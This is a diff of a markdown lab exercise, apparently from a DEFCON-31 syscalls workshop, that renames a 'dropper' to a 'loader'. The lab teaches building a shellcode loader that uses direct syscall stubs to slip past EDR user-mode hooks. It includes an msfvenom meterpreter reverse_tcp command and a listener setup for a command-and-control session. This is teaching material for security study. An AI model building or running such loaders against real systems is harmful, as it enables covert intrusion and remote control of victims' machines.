@@ -1,5 +1,5 @@
-## LAB Exercise: Direct Syscall Dropper
-Related to the Win32 dropper, in this exercise we will make the second modification, create the direct syscall dropper and implement the required syscalls or syscall stubs from each of the four native functions directly into the assembly (dropper). We will call this the direct syscall dropper.
+## LAB Exercise: Direct Syscall Loader
+Related to the Win32-API loader, in this exercise we will make the second modification, create the direct syscall loader and implement the required syscalls or syscall stubs from each of the four native functions directly into the assembly (loader). We will call this the direct syscall loader.
 <details>
 
 ![01](https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/a35485b3-764d-49dc-800c-d48ead185465)
@@ -7,20 +7,20 @@ Related to the Win32 dropper, in this exercise we will make the second modificat
 </details>
 
 ## Exercise Tasks: 
-### Build Direct Syscall Dropper
+### Build Direct Syscall Loader
 | Task Nr.  | Task Description |
 | :---:     | ---              |
-| 1         | Download the direct syscall dropper poc from the code section of this chapter.                 |
-| 2         | Most of the code is already implemented in the poc. However, you have to complete the direct syscall dropper by performing the following tasks: <ul><li>Create a new header file ``syscalls.h`` and use the supplied code for syscalls.h, which follows in this playbook. Also include syscalls.h in the main code as header syscalls.h</li><li>Import the ``syscalls.asm`` file as a resource and complete the assembly code by adding the missing assembler code for the remaining three native APIs following the scheme of the already implemented code for NtAllocateVirtualMemory.</li><li>Enable Microsoft Macro Assembler (MASM) in the direct syscall poc in Visual Studio.</li></ul> |
+| 1         | Download the direct syscall loader poc from the code section of this chapter.                 |
+| 2         | Most of the code is already implemented in the poc. However, you have to complete the direct syscall loader by performing the following tasks: <ul><li>Create a new header file ``syscalls.h`` and use the supplied code for syscalls.h, which follows in this playbook. Also include syscalls.h in the main code as header syscalls.h</li><li>Import the ``syscalls.asm`` file as a resource and complete the assembly code by adding the missing assembler code for the remaining three native APIs following the scheme of the already implemented code for NtAllocateVirtualMemory.</li><li>Enable Microsoft Macro Assembler (MASM) in the direct syscall poc in Visual Studio.</li></ul> |
 | 3         | Create a staged x64 meterpreter shellcode with msfvenom, copy it to the poc and compile the poc.                 |
 | 4         | Create and run a staged x64 meterpreter listener using msfconsole.                 |
 | 5         | Run your compiled .exe and check that a stable command and control channel opens.                  |
 
-### Analyse Direct Syscall Dropper
+### Analyse Direct Syscall Loader
 | Task Nr.  | Task Description |
 | :---:     | ---              |
-| 6         | Use the Visual Studio **dumpbin** tool to analyse the syscall dropper. Are any Win32 APIs being imported from kernel32.dll? Is the result what you expected?                   |
-| 7         | Use **x64dbg** to debug or analyse the dropper. <ul><li>Check which Win32 APIs and native APIs are being imported. If they are being imported, from which module or memory location are they being imported? Is the result what you expected?</li><li>Check from which module or memory location the syscalls for the four APIs used are being executed. Is the result what you expected?</li></ul>                 |
+| 6         | Use the Visual Studio **dumpbin** tool to analyse the syscall loader. Are any Win32 APIs being imported from kernel32.dll? Is the result what you expected?                   |
+| 7         | Use **x64dbg** to debug or analyse the loader. <ul><li>Check which Win32 APIs and native APIs are being imported. If they are being imported, from which module or memory location are they being imported? Is the result what you expected?</li><li>Check from which module or memory location the syscalls for the four APIs used are being executed. Is the result what you expected?</li></ul>                 |
 
 ## Visual Studio
 You can download the poc from the code section of this chapter. The code works as follows, shellcode declaration is done as before.
@@ -34,7 +34,7 @@ You can download the poc from the code section of this chapter. The code works a
 </details>
 
 
-The main code of the direct syscall dropper looks like the following and is already implemented in the poc. Again, we use the same native APIs to allocate memory, write memory, create a new thread and wait for exit.
+The main code of the direct syscall loader looks like the following and is already implemented in the poc. Again, we use the same native APIs to allocate memory, write memory, create a new thread and wait for exit.
 <details>
 <summary>Code</summary>
     
@@ -75,7 +75,7 @@ int main() {
 
     
 ### Header File
-Unlike the native dropper, we **no longer ask ntdll.dll** for the function definition of the native APIs we use. But we still want to use the native functions, so we need to define or **directly implement** the structure for all four native functions in a header file. In this case, the header file should be called **syscalls.h**. 
+Unlike the NTAPI-Loader, we **no longer ask ntdll.dll** for the function definition of the native APIs we use. But we still want to use the native functions, so we need to define or **directly implement** the structure for all four native functions in a header file. In this case, the header file should be called **syscalls.h**. 
 
 #### Task
 The **syscalls.h file does not currently exist** in the syscall poc folder, **your task** is to add a new header file named syscalls.h and implement the required code. The code for the syscalls.h file can be found in the code section below. You will also need to include the header ``syscalls.h`` in the main code. 
@@ -167,7 +167,7 @@ extern "C" {         // This is to ensure that the names of the functions are no
     
 
 ### Assembly Instructions
-Furthermore, we do not want to ask ntdll.dll for the syscall stub or the content or code of the syscall stub (assembly instructions ``mov r10, rcx``, ``mov eax, SSN`` etc.) of the native functions we use, instead we have to implement the necessary assembly code in the assembly itself. As mentioned above, instead of using a tool to create the necessary assembly instructions, for the best learning experience we will **manually implement** the **assembly code** in our direct syscall poc. To do this, you will find a file called ``syscalls.asm`` in the direct syscall dropper poc directory, which contains some of the required assembler code. The code below shows the assembler code for the syscall stub of ``NtAllocateVirtualMemory`` which is already implemented in the syscalls.asm file. 
+Furthermore, we do not want to ask ntdll.dll for the syscall stub or the content or code of the syscall stub (assembly instructions ``mov r10, rcx``, ``mov eax, SSN`` etc.) of the native functions we use, instead we have to implement the necessary assembly code in the assembly itself. As mentioned above, instead of using a tool to create the necessary assembly instructions, for the best learning experience we will **manually implement** the **assembly code** in our direct syscall poc. To do this, you will find a file called ``syscalls.asm`` in the direct syscall loader poc directory, which contains some of the required assembler code. The code below shows the assembler code for the syscall stub of ``NtAllocateVirtualMemory`` which is already implemented in the syscalls.asm file. 
 
 <details>
 <summary>Code</summary>
@@ -187,9 +187,9 @@ END  ; End of the module
 </details>
 
 #### Task 
-It is your task to **add** the ``syscalls.asm`` file **as a resource** (existing item) to the direct syscall dropper project and **complete** the **assembler code** or add the **syscall stub** for the other three missing native APIs ``NtWriteVirtualMemory``, ``NtCreateThreadEx`` and ``NtWaitForSingleObject``.
+It is your task to **add** the ``syscalls.asm`` file **as a resource** (existing item) to the direct syscall loader project and **complete** the **assembler code** or add the **syscall stub** for the other three missing native APIs ``NtWriteVirtualMemory``, ``NtCreateThreadEx`` and ``NtWaitForSingleObject``.
 
-If you are unable to complete the assembly code at this time, you can use the assembly code from the solution and paste it into the ``syscalls.asm`` file in the **direct syscall dropper poc**. **Note** that the syscalls IDs are for **Windows 10 Enterprise 22H2** and may not work for your target. You may need to replace the syscalls IDs with the correct syscalls IDs for your target Windows version.
+If you are unable to complete the assembly code at this time, you can use the assembly code from the solution and paste it into the ``syscalls.asm`` file in the **direct syscall loader poc**. **Note** that the syscalls IDs are for **Windows 10 Enterprise 22H2** and may not work for your target. You may need to replace the syscalls IDs with the correct syscalls IDs for your target Windows version.
     
 <details>
     <summary>Solution</summary>
@@ -248,7 +248,7 @@ First, we need to **enable support** for **Microsoft Macro Assembler (MASM)** in
 </details>
 
 #### Task
-We also need to set the **item type** of the **syscalls.asm** file to Microsoft Macro Assembler, otherwise we will get an unresolved symbol error in the context of the native APIs used in the direct syscall dropper. We also set Excluded from Build to no and Content to yes. 
+We also need to set the **item type** of the **syscalls.asm** file to Microsoft Macro Assembler, otherwise we will get an unresolved symbol error in the context of the native APIs used in the direct syscall loader. We also set Excluded from Build to no and Content to yes. 
 <details>
 <summary>Solution</summary> 
     <p align="center">
@@ -272,7 +272,7 @@ msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=IPv4_Redirector_or_IPv4_Ka
 <img width="696" alt="10" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/5b461775-5e65-42a2-8e7d-f3df33de3cd8">
 </p>
 
-The shellcode can then be copied into the direct syscall dropper poc by replacing the placeholder at the unsigned char, and the poc can be compiled as an x64 release.
+The shellcode can then be copied into the direct syscall loader poc by replacing the placeholder at the unsigned char, and the poc can be compiled as an x64 release.
      
 <p align="center">
 <img width="479" alt="11" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/b2931870-579d-4b8d-8b17-87b4f7eb370d">
@@ -282,7 +282,7 @@ The shellcode can then be copied into the direct syscall dropper poc by replacin
 
 ## MSF-Listener
 #### Task
-Before we test the functionality of our direct syscall dropper, we need to create a listener within msfconsole.
+Before we test the functionality of our direct syscall loader, we need to create a listener within msfconsole.
 <details>
     
 **kali>**
@@ -304,7 +304,7 @@ run
 </details>
  
     
-Once the listener has been successfully started, you can run your compiled direct syscall dropper. If all goes well, you should see an incoming command and control session. 
+Once the listener has been successfully started, you can run your compiled direct syscall loader. If all goes well, you should see an incoming command and control session. 
 <details>
     
 <p align="center">
@@ -314,7 +314,7 @@ Once the listener has been successfully started, you can run your compiled direc
         
 
     
-## Dropper Analysis: Dumpbin
+## Loader Analysis: Dumpbin
 #### Task 
 The Visual Studio tool dumpbin can be used to check which Windows APIs are imported via ``kernel32.dll``. The following command can be used to check the imports. Which results do you expect?
 <details>    
@@ -337,10 +337,10 @@ dumpbin /imports Path/to/Direct_Syscall_Dropper.exe
 </details>   
     
     
-## Dropper Analysis: x64dbg
+## Loader Analysis: x64dbg
 #### Task 
-The first step is to run your direct syscall dropper, check that the .exe is running and that a stable meterpreter C2 channel is open. 
-Then we open x64dbg and attach to the running process, note that if you open the direct syscall dropper directly in x64dbg, you need to run the assembly first.
+The first step is to run your direct syscall loader, check that the .exe is running and that a stable meterpreter C2 channel is open. 
+Then we open x64dbg and attach to the running process, note that if you open the direct syscall loader directly in x64dbg, you need to run the assembly first.
      
 <details>
 <p align="center">
@@ -352,19 +352,19 @@ Then we open x64dbg and attach to the running process, note that if you open the
 </details>
      
 #### Task    
-Then we want to check which APIs (Win32 or Native) are being imported and from which module or memory location. Remember that in the direct syscall dropper we no longer use Win32 APIs in the code and have implemented the structure for the native functions directly in the assembly. What results do you expect?
+Then we want to check which APIs (Win32 or Native) are being imported and from which module or memory location. Remember that in the direct syscall loader we no longer use Win32 APIs in the code and have implemented the structure for the native functions directly in the assembly. What results do you expect?
 <details>
     <summary>Results</summary>
      
-Checking the imported symbols in our direct syscall dropper, we should again see that the Win32 APIs ``VirtualAlloc``, ``WriteProcessMemory``, ``CreateThread`` and ``WaitForSingleObject`` are no longer imported by ``kernel32.dll``, or are no longer imported in general. So the result is the same as with dumpbin and seems to be valid. 
+Checking the imported symbols in our direct syscall loader, we should again see that the Win32 APIs ``VirtualAlloc``, ``WriteProcessMemory``, ``CreateThread`` and ``WaitForSingleObject`` are no longer imported by ``kernel32.dll``, or are no longer imported in general. So the result is the same as with dumpbin and seems to be valid. 
      
 ![17](https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/c26f3128-c0e4-4eaa-aeb4-f7e1505ee06c)
      
-Also, looking at the imported symbols (symbols register), we see that instead of asking ntdll.dll for the code of the four required native functions ``NtAllocateVirutalMemory``, ``NtWriteVirtualMemory``, ``NtCreateThreadEx`` and ``NtWaitForSingleObject``, these native functions are implemented directly in the .text region of the dropper itself. 
+Also, looking at the imported symbols (symbols register), we see that instead of asking ntdll.dll for the code of the four required native functions ``NtAllocateVirutalMemory``, ``NtWriteVirtualMemory``, ``NtCreateThreadEx`` and ``NtWaitForSingleObject``, these native functions are implemented directly in the .text region of the loader itself. 
      
 ![18](https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/2a22bae2-7701-4f2d-9596-317f176bc043)  
      
-We can also use the "Follow in Disassembler" function to analyse the direct syscall dropper to identify the lines of code where the calls to the native functions are made. 
+We can also use the "Follow in Disassembler" function to analyse the direct syscall loader to identify the lines of code where the calls to the native functions are made. 
      
 ![19](https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/183d370c-bac5-4734-9712-c7f447f42ded)
 ![20](https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/76436572-988f-4cc7-a775-9757f0e73a64)
@@ -378,7 +378,7 @@ We also want to check in which module the syscall stub or the assembler instruct
 <details>
     <summary>Results</summary>
      
- For example, in the context of the native function ``NtAllocateVirtualMemory``, we use the Follow in Disassembler function and should be able to see that the syscall stub is not retrieved from ntdll.dll, instead the stub is implemented directly into the .text section of the assembly. We can also see that the ``syscall`` statement and the ``return`` statement are executed from the memory location of the direct syscall dropper assembly.   
+ For example, in the context of the native function ``NtAllocateVirtualMemory``, we use the Follow in Disassembler function and should be able to see that the syscall stub is not retrieved from ntdll.dll, instead the stub is implemented directly into the .text section of the assembly. We can also see that the ``syscall`` statement and the ``return`` statement are executed from the memory location of the direct syscall loader assembly.   
      
 ![21](https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/c566ec6c-3895-4695-8635-4f63915af264)
 ![22](https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/8d843ac5-974e-4414-ae09-84454e31c1e7)
@@ -389,9 +389,9 @@ We also want to check in which module the syscall stub or the assembler instruct
 
 ## Summary:
 - Made transition from Native APIs to direct syscalls
-- Dropper imports no longer Windows APIs from kernel32.dll
-- Dropper imports no longer Native APIs from ntdll.dll
-- Syscalls or syscall stubs are implemented into .text section of the dropper itself
+- Loader imports no longer Windows APIs from kernel32.dll
+- Loader imports no longer Native APIs from ntdll.dll
+- Syscalls or syscall stubs are implemented into .text section of the loader itself
 - User mode hooks in ntdll.dll and EDR can be bypassed 
 
 ## Limitations
